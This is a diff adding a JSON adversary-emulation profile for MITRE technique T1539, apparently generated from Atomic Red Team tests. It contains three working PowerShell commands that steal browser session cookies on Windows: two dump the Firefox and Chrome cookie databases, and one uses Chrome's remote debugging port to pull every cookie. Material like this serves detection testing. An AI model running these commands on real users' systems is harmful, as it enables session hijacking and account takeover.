@@ -1,0 +1,41 @@
+{
+  "profile_id": "profile_t1539",
+  "name": "T1539: Steal Web Session Cookie",
+  "tactical_phase": "Host Validation",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1539.",
+  "technique_ids": [
+    "T1539"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1539",
+      "technique_name": "Steal Web Session Cookie",
+      "name": "Steal Firefox Cookies (Windows)",
+      "auto_generated_guid": "4b437357-f4e9-4c84-9fa6-9bcee6f826aa",
+      "executor": "powershell",
+      "command": "stop-process -name \"firefox\" -force -erroraction silentlycontinue\n$CookieDBLocation = get-childitem -path \"$env:appdata\\Mozilla\\Firefox\\Profiles\\*\\cookies.sqlite\"\n\"select host, name, value, path, expiry, isSecure, isHttpOnly, sameSite from [moz_cookies];\" | cmd /c #{sqlite3_path} \"$CookieDBLocation\" | out-file -filepath \"#{output_file}\"\n"
+    },
+    {
+      "technique_id": "T1539",
+      "technique_name": "Steal Web Session Cookie",
+      "name": "Steal Chrome Cookies (Windows)",
+      "auto_generated_guid": "26a6b840-4943-4965-8df5-ef1f9a282440",
+      "executor": "powershell",
+      "command": "stop-process -name \"chrome\" -force -erroraction silentlycontinue\n\"select host_key, name, encrypted_value, path, expires_utc, is_secure, is_httponly from [Cookies];\" | cmd /c #{sqlite3_path} \"#{cookie_db}\" | out-file -filepath \"#{output_file}\"\n"
+    },
+    {
+      "technique_id": "T1539",
+      "technique_name": "Steal Web Session Cookie",
+      "name": "Steal Chrome v127+ cookies via Remote Debugging (Windows)",
+      "auto_generated_guid": "b647f4ee-88de-40ac-9419-f17fac9489a7",
+      "executor": "powershell",
+      "command": "$devToolsPort = 9222\n$testUrl = \"https://www.google.com\"\nstop-process -name \"chrome\" -force -erroraction silentlycontinue\n$chromeProcess = Start-Process \"chrome.exe\" \"$testUrl --remote-debugging-port=$devToolsPort --profile-directory=Default\" -PassThru\nStart-Sleep 10\n$jsonResponse = Invoke-WebRequest \"http://localhost:$devToolsPort/json\" -UseBasicParsing\n$devToolsPages = ConvertFrom-Json $jsonResponse.Content\n$ws_url = $devToolsPages[0].webSocketDebuggerUrl\n$ws = New-Object System.Net.WebSockets.ClientWebSocket\n$uri = New-Object System.Uri($ws_url)\n$ws.ConnectAsync($uri, [System.Threading.CancellationToken]::None).Wait()\n$GET_ALL_COOKIES_REQUEST = '{\"id\": 1, \"method\": \"Network.getAllCookies\"}'\n$buffer = [System.Text.Encoding]::UTF8.GetBytes($GET_ALL_COOKIES_REQUEST)\n$segment = New-Object System.ArraySegment[byte] -ArgumentList $buffer, 0, $buffer.Length\n$ws.SendAsync($segment, [System.Net.WebSockets.WebSocketMessageType]::Text, $true, [System.Threading.CancellationToken]::None).Wait()\n$completeMessage = New-Object System.Text.StringBuilder\ndo {\n    $receivedBuffer = New-Object byte[] 2048\n    $receivedSegment = New-Object System.ArraySegment[byte] -ArgumentList $receivedBuffer, 0, $receivedBuffer.Length\n    $result = $ws.ReceiveAsync($receivedSegment, [System.Threading.CancellationToken]::None).Result\n    $receivedString = [System.Text.Encoding]::UTF8.GetString($receivedSegment.Array, $receivedSegment.Offset, $result.Count)\n    $completeMessage.Append($receivedString)\n} while (-not $result.EndOfMessage)\n$ws.CloseAsync([System.Net.WebSockets.WebSocketCloseStatus]::NormalClosure, \"Closing\", [System.Threading.CancellationToken]::None).Wait()\ntry {\n    $response = ConvertFrom-Json $completeMessage.ToString()\n    $cookies = $response.result.cookies\n} catch {\n    Write-Host \"Error parsing JSON data.\"\n}\nWrite-Host $cookies\nStop-Process $chromeProcess -Force"
+    }
+  ]
+}
